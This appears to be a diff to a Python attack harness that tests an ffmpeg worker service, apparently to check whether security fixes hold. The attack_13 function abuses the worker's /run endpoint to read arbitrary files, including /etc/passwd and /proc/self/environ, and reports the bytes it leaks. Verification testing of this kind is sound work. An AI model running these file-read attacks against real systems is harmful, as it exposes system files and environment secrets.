@@ -493,7 +493,14 @@ def run_args(args, timeout=90):
 
 
 def worker_file_exists(path):
-    """Ask ffmpeg (through /run) to decode a file: rc 0 means it exists."""
+    """Does `path` exist inside the worker container? (observer check)
+
+    Uses `docker exec test -f` when the socket is available, because /run
+    (the attack vector used before) no longer exists after the fixes.
+    """
+    rc = docker_exec(WORKER_CONTAINER, ["test", "-f", path])
+    if rc is not None:
+        return rc == 0
     _, _, body = run_args(["-v", "error", "-i", path, "-f", "null", "-"])
     return body.get("returncode") == 0
 
@@ -751,19 +758,20 @@ def attack_12():
 def attack_13():
     res = Result(13, "/run reads arbitrary files (bytes returned in stdout)",
                  f"{WORKER}/run  -f rawvideo -s 1x1 -i <file> -f rawvideo -")
-    total, hits = 0.0, 0
+    total, hits, codes = 0.0, 0, []
     for path, marker in (("/etc/passwd", "root:x:0:0"),
                          ("/proc/self/environ", "SHARED_DATA_DIR"),
                          ("/usr/local/bin/ffmpeg_worker.py", "class FFmpegHandler")):
         s, t, body = run_args(["-v", "error", "-f", "rawvideo", "-pix_fmt", "gray",
                                "-s", "1x1", "-i", path, "-f", "rawvideo", "-"])
         total += t
+        codes.append(s)
         stdout = body.get("stdout", "") or ""
         found = marker in stdout
         hits += found
         res.add(f"{path}: HTTP {s}, {len(stdout)} bytes leaked, contains "
                 f"{marker!r}: {found}; first bytes: {snip(stdout.replace(chr(0), ' '), 80)}")
-    res.status, res.seconds = "200", total
+    res.status, res.seconds = "/".join(map(str, codes)), total
     res.verdict = "WORKED" if hits else "BLOCKED"
     report(res)
 
